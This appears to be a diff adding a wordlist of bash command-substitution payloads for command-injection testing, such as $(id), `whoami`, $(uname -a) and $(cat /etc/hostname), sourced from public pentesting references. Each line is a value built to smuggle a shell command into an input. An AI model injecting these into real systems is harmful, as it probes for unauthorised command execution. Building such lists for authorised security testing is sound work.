@@ -1,0 +1,12 @@
+# cmdi / bash_sub — bash command substitution payloads. Provenance:
+# PayloadsAllTheThings OS-Command-Injection § bash, HackTricks /pentesting-web/command-injection.
+$(id)
+`id`
+$(whoami)
+$(uname -a)
+$(echo aranumcanary)
+$(hostname)
+$(cat /etc/hostname)
+`whoami`
+`uname`
+$(id;echo)
